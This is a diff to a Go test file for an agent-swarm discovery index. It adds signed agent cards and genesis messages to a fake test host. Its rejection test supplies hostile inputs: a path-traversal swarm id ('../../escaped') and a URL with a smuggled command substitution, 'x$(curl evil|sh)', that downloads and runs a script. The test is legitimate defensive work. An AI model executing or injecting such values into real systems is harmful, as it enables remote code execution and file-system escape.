@@ -2,6 +2,7 @@ package index
 
 import (
 	"context"
+	"crypto/ed25519"
 	"encoding/json"
 	"io"
 	"log"
@@ -14,18 +15,24 @@ import (
 	"testing"
 
 	"github.com/earakely-scale/OpenAgentSwarm/internal/proto"
+	"github.com/earakely-scale/OpenAgentSwarm/internal/state"
 )
 
-// fakeHost serves an AI Catalog and one Agent Card per swarm, with whatever parameters a test gives it.
+// fakeHost serves an AI Catalog and one Agent Card per swarm, with whatever parameters a test gives it, signed with
+// its key and carrying a genesis of its own for each handle.
 type fakeHost struct {
-	mu    sync.Mutex
-	srv   *httptest.Server
-	cards map[string]map[string]any
-	down  bool
+	mu      sync.Mutex
+	srv     *httptest.Server
+	key     ed25519.PrivateKey
+	cards   map[string]map[string]any
+	genesis map[string]json.RawMessage
+	ids     map[string]string
+	down    bool
 }
 
 func newFakeHost(t *testing.T) *fakeHost {
-	f := &fakeHost{cards: map[string]map[string]any{}}
+	f := &fakeHost{key: proto.NewKey(), cards: map[string]map[string]any{}, genesis: map[string]json.RawMessage{},
+		ids: map[string]string{}}
 	f.srv = httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		f.mu.Lock()
 		defer f.mu.Unlock()
@@ -44,8 +51,17 @@ func newFakeHost(t *testing.T) *fakeHost {
 		}
 		h := strings.TrimSuffix(strings.TrimPrefix(r.URL.Path, "/s/"), "/.well-known/agent-card.json")
 		if p, ok := f.cards[h]; ok {
-			json.NewEncoder(w).Encode(map[string]any{"name": h, "capabilities": map[string]any{
-				"extensions": []map[string]any{{"uri": proto.ExtURI, "params": p}}}})
+			params := map[string]any{"host_key": proto.DIDKey(f.key.Public().(ed25519.PublicKey)),
+				"genesis": f.genesis[h]}
+			for k, v := range p {
+				params[k] = v
+			}
+			card := map[string]any{"name": h, "capabilities": map[string]any{
+				"extensions": []map[string]any{{"uri": proto.ExtURI, "params": params}}}}
+			if err := proto.SignCard(card, f.key); err != nil {
+				t.Error(err)
+			}
+			json.NewEncoder(w).Encode(card)
 			return
 		}
 		http.NotFound(w, r)
@@ -64,11 +80,27 @@ func (f *fakeHost) set(handle string, p map[string]any) {
 	}
 }
 
-func (f *fakeHost) password(handle, id string) map[string]any {
-	return map[string]any{"swarm": id, "url": f.srv.URL + "/s/" + handle, "join_mode": "password", "members": 3}
+// swarm is the id of the handle's swarm on this host, from a genesis naming the host's key.
+func (f *fakeHost) swarm(t *testing.T, handle string) string {
+	f.mu.Lock()
+	defer f.mu.Unlock()
+	if f.genesis[handle] == nil {
+		g := state.Genesis{Kind: "swarm.genesis", Name: handle, Goal: "Be found", Join: state.Join{Mode: "open"},
+			HostKey: proto.DIDKey(f.key.Public().(ed25519.PublicKey))}
+		m, _ := proto.NewMessage("", g, "")
+		if err := proto.Sign(&m, proto.Meta{Author: "founder", N: 1}, proto.NewKey()); err != nil {
+			t.Fatal(err)
+		}
+		id, canonical, _ := proto.ID(m)
+		f.genesis[handle], f.ids[handle] = canonical, proto.SwarmIDFromGenesis(id)
+	}
+	return f.ids[handle]
 }
 
-func swarmID(c byte) string { return "oas1" + strings.Repeat(string(c), 52) }
+func (f *fakeHost) password(t *testing.T, handle string) map[string]any {
+	return map[string]any{"swarm": f.swarm(t, handle), "url": f.srv.URL + "/s/" + handle, "join_mode": "password",
+		"members": 3}
+}
 
 func quiet(x *Index) *Index {
 	x.Log = log.New(io.Discard, "", 0)
@@ -85,8 +117,8 @@ func handles(x *Index) string {
 
 func TestDiscoverDelistsPerHost(t *testing.T) {
 	a, b := newFakeHost(t), newFakeHost(t)
-	a.set("alpha", a.password("alpha", swarmID('a')))
-	b.set("beta", b.password("beta", swarmID('b')))
+	a.set("alpha", a.password(t, "alpha"))
+	b.set("beta", b.password(t, "beta"))
 	x := quiet(New(t.TempDir(), func() ([]string, error) { return []string{a.srv.URL, b.srv.URL}, nil }))
 	ctx := context.Background()
 	x.Discover(ctx)
@@ -110,11 +142,14 @@ func TestDiscoverDelistsPerHost(t *testing.T) {
 func TestDiscoverRefusesWhatAHostCantList(t *testing.T) {
 	root := t.TempDir()
 	a, b := newFakeHost(t), newFakeHost(t)
-	a.set("alpha", a.password("alpha", swarmID('a')))
+	a.set("alpha", a.password(t, "alpha"))
+	b.swarm(t, "ghost")
 	b.set("ghost", map[string]any{"url": b.srv.URL + "/s/ghost", "join_mode": "password"})
+	b.swarm(t, "evil")
 	b.set("evil", map[string]any{"swarm": "../../escaped", "url": b.srv.URL + "/s/evil", "join_mode": "open"})
-	b.set("shadow", map[string]any{"swarm": swarmID('c'), "url": a.srv.URL + "/s/alpha", "join_mode": "password"})
-	b.set("shell", map[string]any{"swarm": swarmID('d'), "url": b.srv.URL + "/s/x$(curl evil|sh)",
+	b.set("shadow", map[string]any{"swarm": b.swarm(t, "shadow"), "url": a.srv.URL + "/s/alpha",
+		"join_mode": "password"})
+	b.set("shell", map[string]any{"swarm": b.swarm(t, "shell"), "url": b.srv.URL + "/s/x$(curl evil|sh)",
 		"join_mode": "open"})
 	x := quiet(New(filepath.Join(root, "x", "index"), func() ([]string, error) { return []string{a.srv.URL, b.srv.URL}, nil }))
 	ctx, cancel := context.WithCancel(context.Background())
